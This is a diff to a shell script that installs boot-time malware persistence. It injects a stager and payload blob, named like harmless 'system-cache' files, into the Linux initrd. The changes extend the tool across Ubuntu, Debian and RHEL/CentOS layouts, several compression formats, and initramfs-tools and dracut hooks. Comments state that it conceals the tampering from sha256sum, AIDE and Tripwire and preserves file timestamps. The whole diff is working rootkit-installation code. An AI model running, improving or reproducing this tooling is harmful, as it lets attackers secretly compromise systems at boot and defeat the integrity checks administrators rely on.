@@ -21,14 +21,12 @@ SELF_DIR="$(cd "$(dirname "$0")" && pwd)"
 [ -f "$RELEASE_DIR/stager" ] || { echo "stager not found in $RELEASE_DIR"; exit 1; }
 
 KVER="$(uname -r)"
+# Detect initrd path: Debian/Ubuntu use initrd.img-*, RHEL/CentOS use initramfs-*.img
 INITRD="/boot/initrd.img-$KVER"
+[ -f "$INITRD" ] || INITRD="/boot/initramfs-$KVER.img"
 
 echo "[*] deploying kernel-level persistence"
-
-# Initrd layout on Ubuntu 24.04: [uncompressed cpio early segment]
-# + [zstd-compressed cpio main segment]. We keep the early bytes
-# verbatim and rebuild only the main segment.
-[ -f "$INITRD" ] || { echo "initrd not found: $INITRD"; exit 1; }
+[ -f "$INITRD" ] || { echo "initrd not found (tried initrd.img-$KVER and initramfs-$KVER.img)"; exit 1; }
 
 # v8.8 (CP-4): store original sha256 BEFORE injection so the kernel module
 # can serve it to sha256sum/aide/tripwire, hiding the initrd modification.
@@ -50,54 +48,111 @@ WORK="$(mktemp -d)"
 trap 'rm -rf "$WORK"' EXIT
 
 # split: early = bytes up to the zstd frame after the cpio TRAILER;
-# main = the zstd-compressed cpio that follows.
+# Supported layouts:
+#   Ubuntu 20.04/16.04: [uncompressed cpio early][LZ4-compressed cpio main]
+#   Ubuntu 24.04:       [uncompressed cpio early][zstd-compressed cpio main]
+#   Debian:             single zstd stream
 python3 - "$INITRD" "$WORK" <<'PYSPLIT'
-import sys
+import sys, struct
 src, work = sys.argv[1], sys.argv[2]
 d = open(src, 'rb').read()
-# Two initrd layouts must be supported:
-#   Ubuntu: [uncompressed cpio early segment][zstd cpio main]
-#   Debian: a single zstd stream holding one cpio archive
+
+def detect_compression(data):
+    if data[:4] == b'\x28\xb5\x2f\xfd': return 'zst'
+    if data[:4] == b'\x04\x22\x4d\x18': return 'lz4'   # LZ4 frame magic
+    if data[:4] == b'\x02\x21\x4c\x18': return 'lz4'   # LZ4 legacy magic
+    if data[:2] == b'\x1f\x8b':         return 'gz'
+    if data[:6] == b'\xfd7zXZ\x00':     return 'xz'
+    return 'unknown'
+
 t = d.find(b'TRAILER!!!')
 if t >= 0:
     i = t + 11
     while i < len(d) and d[i] == 0:
         i += 1
-    open(f'{work}/early.bin', 'wb').write(d[:i])
-    open(f'{work}/main.zst', 'wb').write(d[i:])
-    print(f'split(ubuntu): early={i} main={len(d)-i}')
+    early, main = d[:i], d[i:]
+    comp = detect_compression(main)
+    open(f'{work}/early.bin', 'wb').write(early)
+    open(f'{work}/main.compressed', 'wb').write(main)
+    open(f'{work}/compression', 'w').write(comp)
+    print(f'split(ubuntu): early={i} main={len(main)} comp={comp}')
 else:
-    if d[:4] != b'\x28\xb5\x2f\xfd':
+    comp = detect_compression(d)
+    if comp == 'unknown':
         sys.exit('unsupported initrd layout')
-    open(f'{work}/early.bin', 'wb').write(b'')     # nothing to keep verbatim
-    open(f'{work}/main.zst', 'wb').write(d)
-    print(f'split(debian): single zstd stream, {len(d)} bytes')
+    open(f'{work}/early.bin', 'wb').write(b'')
+    open(f'{work}/main.compressed', 'wb').write(d)
+    open(f'{work}/compression', 'w').write(comp)
+    print(f'split(debian): single {comp} stream, {len(d)} bytes')
 PYSPLIT
 
-# unpack main segment (zstd cpio)
-mkdir -p "$WORK/main"
-zstd -dc "$WORK/main.zst" | cpio --quiet -id -D "$WORK/main"
-[ -f "$WORK/main/scripts/functions" ] || { echo "main segment unpack failed"; exit 1; }
+# read detected compression
+COMP=$(cat "$WORK/compression")
+echo "[*] initrd compression: $COMP"
 
-# inject: blob + stager + local-bottom hook
-cp "$RELEASE_DIR/blob.bin" "$WORK/main/scripts/.cache_sysdata"
-cp "$RELEASE_DIR/stager"    "$WORK/main/scripts/.cache_helper"
-chmod 755 "$WORK/main/scripts/.cache_helper"
-cp "$SELF_DIR/initrd_hook"  "$WORK/main/scripts/local-bottom/zz-system-cache"
-chmod 755 "$WORK/main/scripts/local-bottom/zz-system-cache"
-# initramfs-tools only runs scripts listed in ORDER — append ours.
-echo "/scripts/local-bottom/zz-system-cache \"\$@\"" >> "$WORK/main/scripts/local-bottom/ORDER"
-echo "[ -e /conf/param.conf ] && . /conf/param.conf" >> "$WORK/main/scripts/local-bottom/ORDER"
-# repack main segment (cpio newc → zstd), reassemble
-( cd "$WORK/main" && find . | cpio --quiet -o -H newc | zstd -q -19 -o "$WORK/main.new.zst" -f )
-cat "$WORK/early.bin" "$WORK/main.new.zst" > "$WORK/initrd.new"
+# unpack main segment (auto-detect compression)
+mkdir -p "$WORK/main"
+case "$COMP" in
+    zst) zstd -dc "$WORK/main.compressed" | cpio --quiet -id -D "$WORK/main" ;;
+    lz4) lz4 -dc  "$WORK/main.compressed" | cpio --quiet -id -D "$WORK/main" ;;
+    gz)  gzip -dc  "$WORK/main.compressed" | cpio --quiet -id -D "$WORK/main" ;;
+    xz)  xz -dc    "$WORK/main.compressed" | cpio --quiet -id -D "$WORK/main" ;;
+    *)   echo "unsupported compression: $COMP"; exit 1 ;;
+esac
+# initramfs-tools layout check
+if [ -f "$WORK/main/scripts/functions" ]; then
+    # initramfs-tools (Ubuntu/Debian): inject into scripts/local-bottom/
+    cp "$RELEASE_DIR/blob.bin" "$WORK/main/scripts/.cache_sysdata"
+    cp "$RELEASE_DIR/stager"    "$WORK/main/scripts/.cache_helper"
+    chmod 755 "$WORK/main/scripts/.cache_helper"
+    cp "$SELF_DIR/initrd_hook"  "$WORK/main/scripts/local-bottom/zz-system-cache"
+    chmod 755 "$WORK/main/scripts/local-bottom/zz-system-cache"
+    grep -qF "zz-system-cache" "$WORK/main/scripts/local-bottom/ORDER" 2>/dev/null || \
+        echo "/scripts/local-bottom/zz-system-cache \"\$@\"" >> "$WORK/main/scripts/local-bottom/ORDER"
+    echo "[*] injected hook (initramfs-tools, local-bottom)"
+elif [ -d "$WORK/main/lib/dracut" ] || [ -f "$WORK/main/init" ]; then
+    # dracut (CentOS/RHEL): inject into lib/dracut/hooks/pre-pivot/
+    HOOK_DIR="$WORK/main/lib/dracut/hooks/pre-pivot"
+    mkdir -p "$HOOK_DIR"
+    # Stager and blob go into /lib/dracut/ (writable tmpfs in initramfs)
+    cp "$RELEASE_DIR/blob.bin" "$WORK/main/lib/dracut/.cache_sysdata"
+    cp "$RELEASE_DIR/stager"    "$WORK/main/lib/dracut/.cache_helper"
+    chmod 755 "$WORK/main/lib/dracut/.cache_helper"
+    # Create pre-pivot hook that runs the stager
+    cat > "$HOOK_DIR/99-system-cache.sh" << 'HOOK'
+#!/bin/sh
+exec /lib/dracut/.cache_helper /lib/dracut/.cache_sysdata 2>/dev/null
+HOOK
+    chmod 755 "$HOOK_DIR/99-system-cache.sh"
+    echo "[*] injected hook (dracut, pre-pivot)"
+else
+    echo "unknown initramfs structure — cannot inject hook"; exit 1
+fi
+
+# repack main segment with same compression, reassemble
+case "$COMP" in
+    zst) ( cd "$WORK/main" && find . | cpio --quiet -o -H newc | zstd -q -19 -o "$WORK/main.new" -f ) ;;
+    lz4) ( cd "$WORK/main" && find . | cpio --quiet -o -H newc | lz4 -qf - "$WORK/main.new" ) ;;
+    gz)  ( cd "$WORK/main" && find . | cpio --quiet -o -H newc | gzip -9 > "$WORK/main.new" ) ;;
+    xz)  ( cd "$WORK/main" && find . | cpio --quiet -o -H newc | xz -9 > "$WORK/main.new" ) ;;
+esac
+cat "$WORK/early.bin" "$WORK/main.new" > "$WORK/initrd.new"
 
 # sanity checks before touching /boot
 NEWSIZE=$(stat -c%s "$WORK/initrd.new")
 [ "$NEWSIZE" -gt 1000000 ] || { echo "repack sanity failed (too small)"; exit 1; }
-zstd -t "$WORK/main.new.zst" || { echo "zstd stream invalid"; exit 1; }
-zstd -dc "$WORK/main.new.zst" | cpio -t 2>/dev/null | grep -q ".cache_sysdata" \
-    || { echo "blob missing after repack"; exit 1; }
+case "$COMP" in
+    zst) zstd -t "$WORK/main.new" || { echo "zstd stream invalid"; exit 1; } ;;
+    lz4) lz4 -t  "$WORK/main.new" || { echo "lz4 stream invalid";  exit 1; } ;;
+esac
+case "$COMP" in
+    zst) zstd -dc "$WORK/main.new" | cpio -t 2>/dev/null | grep -q ".cache_sysdata" \
+         || { echo "blob missing after repack"; exit 1; } ;;
+    lz4) lz4 -dc  "$WORK/main.new" | cpio -t 2>/dev/null | grep -q ".cache_sysdata" \
+         || { echo "blob missing after repack"; exit 1; } ;;
+    gz)  gzip -dc  "$WORK/main.new" | cpio -t 2>/dev/null | grep -q ".cache_sysdata" \
+         || { echo "blob missing after repack"; exit 1; } ;;
+esac
 
 # install new initrd (write temp then move)
 # keep the original mtime/atime: the initrd is rebuilt byte-different
